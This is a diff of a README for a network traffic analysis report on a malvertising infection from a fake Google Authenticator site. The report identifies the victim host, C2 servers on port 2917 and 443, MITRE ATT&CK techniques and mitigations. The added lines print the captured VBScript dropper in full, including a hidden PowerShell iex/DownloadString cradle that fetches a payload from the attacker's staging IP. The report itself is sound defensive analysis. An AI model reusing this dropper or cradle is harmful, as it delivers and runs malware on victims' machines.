@@ -1,6 +1,6 @@
 # Network Traffic Analysis — Fake Google Authenticator Site
 
-Investigated a pcap from a malvertising-driven malware infection, identifying the victim host, mapping multi-stage C2 infrastructure across three IPs, extracting 12 IOCs, and mapping 8 MITRE ATT&CK techniques from network evidence.
+I investigated a pcap from a malvertising-driven malware infection, identified the victim host, C2 infrastructure, extracted 12 IOCs, and cited 8 MITRE ATT&CK techniques from network evidence.
 
 ## Table of Contents
 
@@ -79,8 +79,8 @@ Investigate a pcap from a suspected malware infection to identify the victim hos
 
 | Tactic | ID | Technique | Observation | Evidence Source |
 |--------|----|-----------|-------------|----------------|
-| Resource Development | [T1583.008](https://attack.mitre.org/techniques/T1583/008/) | Acquire Infrastructure: Malvertising | Attacker purchased Bing ad leading to fake Google Authenticator page | Scenario context |
-| Execution | [T1204.002](https://attack.mitre.org/techniques/T1204/002/) | User Execution: Malicious File | User downloaded and executed malicious file from fake page | Scenario context |
+| Resource Development | [T1583.008](https://attack.mitre.org/techniques/T1583/008/) | Acquire Infrastructure: Malvertising | Link appeared in a malicious Bing ad leading to fake Google Authenticator page | Scenario |
+| Execution | [T1204.002](https://attack.mitre.org/techniques/T1204/002/) | User Execution: Malicious File | User downloaded and executed malicious file from fake page | Scenario |
 | Execution | [T1059.005](https://attack.mitre.org/techniques/T1059/005/) | Command and Scripting Interpreter: Visual Basic | VBScript dropper fetched from `5.252.153.241` created shell object and launched hidden PowerShell | pcap (stream 60) |
 | Execution | [T1059.001](https://attack.mitre.org/techniques/T1059/001/) | Command and Scripting Interpreter: PowerShell | `iex` + `DownloadString` download cradle executed `29842.ps1` in memory | pcap (stream 60) |
 | Command and Control | [T1105](https://attack.mitre.org/techniques/T1105/) | Ingress Tool Transfer | VBScript dropper and PowerShell payload downloaded from `5.252.153.241` | pcap (streams 60, 61) |
@@ -100,11 +100,11 @@ Investigate a pcap from a suspected malware infection to identify the victim hos
 
 ## Analysis Methodology
 
-### Step 1: Downloading the pcap
+### Data and Environment Setup
 
-I downloaded the pcap file from [malware-traffic-analysis.net](https://www.malware-traffic-analysis.net/2025/01/22/index.html).
+I downloaded the pcap file from [malware-traffic-analysis.net](https://www.malware-traffic-analysis.net/2025/01/22/index.html) and loaded into Wireshark.
 
-### Step 2: Initial Analysis
+### Initial Traffic Inspection
 
 I ran `Statistics -> Capture File Properties` and documented the results below:
 
@@ -127,6 +127,8 @@ I ran `Statistics -> Capture File Properties` and documented the results below:
 
 I ran `Statistics → Protocol Hierarchy` to assess the distribution of protocols. I noticed that raw binary accounts for only .05% of packets, but 25% of bytes which is suspicious.
 
+![Protocol Hierarchy](screenshots/01-protocol-hierarchy.png)
+
 <details><summary>Protocol Hierarchy</summary>
 
 | Protocol | % Packets | % Bytes | Notes |
@@ -148,13 +150,21 @@ I ran `Statistics → Protocol Hierarchy` to assess the distribution of protocol
 
 I ran `Statistics → Conversations` and sorted by bytes to identify which IP pairs were transferring the most data. Three external IPs stood out for high data volume: `45.125.66.32` (10.2 MB), `5.252.153.241` (6.8 MB), and `45.125.66.252` (2.3 MB).
 
-### Step 3: Identifying the victim host
+![TCP Conversations](screenshots/02-tcp-conversations-by-bytes.png)
+
+### Victim Identification
 
 I filtered for `dhcp` and expanded the DHCP ACK packet details. The field "Your (client) IP address" confirmed the victim IP to be `10.1.17.215`. The "Client MAC address" field showed `00:d0:b7:26:4a:74`.
 
+![Victim IP and MAC Identification](screenshots/03-victim-identification.png)
+
 I then filtered for `nbns` to determine the Host Name to be `DESKTOP-L8C5GSJ` in the packet details.
 
+![Hostname Identification](screenshots/07-nbns-hostname-identification.png)
+
 From there I filtered for `kerberos.CNameString`, from which I identified the username, `shutchenson`.
+
+![Username Identification](screenshots/08-kerberos-username-identification.png)
 
 | Detail | Value |
 |--------|-------|
@@ -163,16 +173,18 @@ From there I filtered for `kerberos.CNameString`, from which I identified the us
 | Host Name | `DESKTOP-L8C5GSJ` |
 | Username | `shutchenson` |
 
-### Step 4: Find the fake domain and initial infection
+### Initial Infection Analysis
 
 Based on the scenario, I looked for a page that could be a fake authenticator by filtering for `dns contains "authenticat"`. This surfaced a suspicious URL: `google-authenticator.burleson-appliance.net` at `104.21.64.1`.
 I then filtered for `ip.addr == 104.21.64.1 && ip.addr == 10.1.17.215`.
+
+![Initial URL Identification](screenshots/05-url-identification.png)
 
 A legitimate Google authenticator link would not appear on an unrelated .net subdomain. This is likely a legitimate domain that was compromised by the attacker. A WHOIS lookup shows that the domain resolves to a Cloudflare IP, masking the origin server and complicating takedown.
 
 I noted that the connection began at: `2025-01-22T14:45:34.800333000-0500` and sent 42 packets total.
 
-### Step 5: Identifying C2 traffic
+### C2 Infrastructure Analysis
 
 #### WHOIS Lookups
 
@@ -351,6 +363,8 @@ I analyzed each of the four suspicious IPs individually in the sections below.
 
 I filtered for `ip.addr == 10.1.17.215 && ip.addr == 45.125.66.32`, then navigated to `Statistics → Conversations → TCP`. I found that all 9 TCP streams use destination **port 2917** (T1571) which is not a commonly used port. I also noticed that streams came in groups of 3, starting with a large server → victim stream, then smaller streams. Most of this data coming from the server indicates that the server is pushing data to the victim. These transfers occurred at roughly regular intervals within each cluster.
 
+![TCP Conversations 45.125.66.32](screenshots/06-suspicious-ips.png)
+
 <details>
 <summary>Raw Conversation Data — 45.125.66.32</summary>
 
@@ -370,7 +384,11 @@ I filtered for `ip.addr == 10.1.17.215 && ip.addr == 45.125.66.32`, then navigat
 
 I filtered for `tls.handshake.type == 1 && ip.src == 10.1.17.215 && ip.dst == 45.125.66.32` and checked a Client Hello packet details. I identified the SNI to be: `45.125.66.32`. It is irregular as we would typically expect to see a domain name, not an IP address.
 
+![TLS SNI as IP Identification](screenshots/11-client-hello-ip-as-sni-45.125.66.32.png)
+
 I then filtered for `tls.handshake.type == 11 && ip.src == 45.125.66.32`. I opened one of the packet details and noticed that the certificate was self-signed, not from a legitimate Certificate Authority, and that the country code was `XX` and that the state and city fields were `N/A`. This indicates that the attacker generated a throwaway certificate (T1573).
+
+![Self-Signed Certificate 45.125.66.32](screenshots/10-self-signed-cert-45.125.66.32.png)
 
 **Conclusion: Confirmed C2** (T1571, T1573)
 
@@ -380,7 +398,11 @@ I filtered for `ip.addr == 10.1.17.215 && ip.addr == 45.125.66.252`, then naviga
 
 I filtered for `tls.handshake.type == 1 && ip.src == 10.1.17.215 && ip.dst == 45.125.66.252` and checked the Client Hello packet details. I saw the same pattern which I observed with `45.125.66.32`: No SNI extension was present and the client connected directly by IP with no domain name.
 
+![TLS Client Hello No SNI](screenshots/12-client-hello-no-sni-45.125.66.252.png)
+
 I then filtered for `tls.handshake.type == 11 && ip.src == 45.125.66.252` and inspected the server certificate. The certificate was self-signed with `countryName=XX`, `stateOrProvinceName=N/A`, `localityName=N/A`, and `commonName=45.125.66.252: Self-signed certificate`. This was an identical pattern to the `45.125.66.32` certificate (T1573).
+
+![Self-Signed Certificate 45.125.66.252](screenshots/09-self-signed-cert-45.125.66.252.png)
 
 **Conclusion: Confirmed C2** (T1573)
 
@@ -398,7 +420,16 @@ I filtered for `ip.addr == 10.1.17.215 && ip.addr == 5.252.153.241`, then naviga
 | Response Size | 417 bytes | |
 | Content | VBScript component | |
 
+![Stream 60 VBScript Dropper](screenshots/15-stream60-vbscript-dropper.png)
+
 **VBScript execution chain:**
+
+```vbscript
+Set objShell = CreateObject("Wscript.Shell")
+objShell.Run "cmd /c start /min powershell -NoProfile -WindowStyle Hidden -Command ""iex (new-object System.Net.WebClient).'DownloadString'('http://5.252.153.241:80/api/file/get-file/29842.ps1') #URL: https://teams.microsoft.com""", 0, True
+objShell.Run "cmd /c start https://azure.microsoft.com", 0, False
+```
+
 1. Creates a Windows shell object: `CreateObject("Wscript.Shell")`
 2. Launches hidden PowerShell: `cmd /c start /min powershell -NoProfile -WindowStyle Hidden`
 3. Opens decoy page `https://azure.microsoft.com` to appear legitimate
@@ -428,6 +459,8 @@ I filtered for `ip.addr == 10.1.17.215 && ip.addr == 5.252.153.241`, then naviga
 | URL Pattern | Numeric ID only — no `/api/file/get-file/` path |
 | Timing | ~9 minutes after initial infection |
 
+![Stream 162 C2 Beacon 404](screenshots/16-stream162-c2-beacon-404.png)
+
 **Conclusion:** Malware attempted C2 beaconing (T1071.001); server didn't have the file.
 
 ##### 82.221.136.26
@@ -436,15 +469,18 @@ I filtered for `ip.addr == 10.1.17.215 && ip.addr == 82.221.136.26`, then naviga
 
 I filtered for `tls.handshake.type == 1 && ip.src == 10.1.17.215 && ip.dst == 82.221.136.26` and checked the Client Hello packet details. I identified the SNI to be `authenticatoor.org`, presumably a typosquat of "authenticator". The TLS version was 1.2.
 
+![Authenticatoor SNI Packet List](screenshots/13-authenticatoor-sni-packet-list.png)
+![Authenticatoor SNI Packet Detail](screenshots/14-authenticatoor-sni-packet-detail.png)
+
 I then filtered for `tls.handshake.type == 11 && ip.src == 82.221.136.26` to inspect the server certificate, but the filter returned no results. The SNI alone is sufficient to confirm this connection is malicious.
 
-**Conclusion:** Initial payload delivery server — served the fake Google Authenticator page. Not C2; no post-infection communication pattern observed.
+**Conclusion:** Initial payload delivery server, whichserved the fake Google Authenticator page. Not C2, as there was no post-infection communication pattern observed.
 
-### Step 6: Cross-referencing threat intel
+### Cross-referencing threat intel
 
 Many of the same IOCs appear in both this pcap and the Unit 42 threat intel: `5.252.153.241`, `45.125.66.32`, `45.125.66.252`, port 2917, the self-signed certs, and the `/api/file/get-file/` URL pattern. This confirms that this is the same threat actor.
 
-However there are differences between the two scenarios. Different subdomains on `burleson-appliance.net` are used, different numeric callback IDs are used, and the initial filenames are different. Unit 42 also found file SHA256 hashes, persistence through running TeamViewer.exe every time the user logs in, and DLL sideloading. The pcap analysis in this report is limited to analyzing network packets, so these endpoint-level artifacts are not observable from the network capture alone.
+However there are differences between the two scenarios. Different subdomains on `burleson-appliance.net` are used, different numeric callback IDs are used, and the initial filenames are different. Unit 42 also found file SHA256 hashes, persistence through running TeamViewer.exe every time the user logs in, and DLL sideloading. The pcap analysis in this report is limited to analyzing network packets, so these details are not observable in this case.
 
 ---
 
@@ -454,7 +490,7 @@ However there are differences between the two scenarios. Different subdomains on
 
 This incident began when a user searched for Google Authenticator on Bing and clicked a malicious ad that redirected to a fake download page hosted on the compromised domain, `burleson-appliance.net`. The downloaded file executed a VBScript dropper that launched a hidden PowerShell session, which downloaded and executed a payload. The payload then established encrypted C2 communication with two IPs in the same Lithuanian hosting block, `45.125.66.32` on port 2917 and `45.125.66.252` on port 443, both using self-signed TLS certificates. A third IP, `5.252.153.241`, served as both the staging server for payload delivery and a C2 beaconing endpoint.
 
-Cross-referencing with Unit 42 campaign reporting confirms this is part of a broader malvertising campaign targeting multiple software brands (Microsoft Teams, Google Authenticator) through short-lived Bing ads and shared infrastructure.
+Cross-referencing with Unit 42 campaign reporting confirms this is part of a broader malvertising campaign targeting multiple software brands (Microsoft Teams, Google Authenticator) through Bing ads and shared infrastructure.
 
 ### Recommendations
 
@@ -465,7 +501,7 @@ The infection chain started with a malicious Bing ad. Browser-level ad-blocking 
 The VBScript dropper executed via `wscript.exe` and spawned a hidden PowerShell process. Windows ASR rules can block VBScript and JavaScript from launching child processes, which would have broken the execution chain.
 
 **3. Enforce PowerShell Constrained Language Mode and script signing ([M1045](https://attack.mitre.org/mitigations/M1045/), [M1038](https://attack.mitre.org/mitigations/M1038/))**
-The second-stage payload was executed in memory via `iex` + `DownloadString` — a well-known PowerShell download cradle. Requiring signed scripts and enabling Constrained Language Mode would have prevented this execution method. PowerShell script block logging should also be enabled to capture the full command text for detection.
+The second-stage payload was executed in memory via `iex` + `DownloadString`, which is a well-known PowerShell download cradle. Requiring signed scripts and enabling Constrained Language Mode would have prevented this execution method. PowerShell script block logging should also be enabled to capture the full command text for detection.
 
 **4. Filter outbound traffic to unapproved external destinations ([M1037](https://attack.mitre.org/mitigations/M1037/))**
 The malware downloaded payloads from `5.252.153.241` over HTTP and established C2 over TLS to two IPs in a Lithuanian hosting block. Restricting outbound HTTP/HTTPS connections from endpoints to only approved destinations, particularly from processes like `powershell.exe` and `wscript.exe`, would have blocked both the payload download and the C2 communication.
@@ -490,15 +526,12 @@ The user initiated the infection by downloading a file from a site reached throu
 network-traffic-analysis/
 ├── README.md
 ├── screenshots/
-│   ├── 01-dhcp-victim-id.png
-│   ├── 02-vbscript-dropper-stream60.png
-│   ├── 03-self-signed-cert-45.125.66.32.png
-│   ├── 04-tcp-conversations-suspicious-ips.png
-│   └── 05-client-hello-missing-sni.png
-├── evidence/
-│   └── pcap-file-properties.txt
-└── iocs/
-    └── ioc-table.csv
+│   ├── 01-protocol-hierarchy.png
+│   ├── 02-tcp-conversations-by-bytes.png
+│   ├── ...
+│   └── 16-stream162-c2-beacon-404.png
+└── evidence/
+    └── pcap-file-properties.txt
 ```
 
 ---
@@ -526,3 +559,6 @@ network-traffic-analysis/
 - [MITRE ATT&CK M1020 — SSL/TLS Inspection](https://attack.mitre.org/mitigations/M1020/)
 - [MITRE ATT&CK M1031 — Network Intrusion Prevention](https://attack.mitre.org/mitigations/M1031/)
 - [MITRE ATT&CK M1017 — User Training](https://attack.mitre.org/mitigations/M1017/)
+
+## AI Acknowledgement
+AI was used for Markdown formatting and MITRE ATT&CK technique citations. All core analysis was conducted and verified by the author.
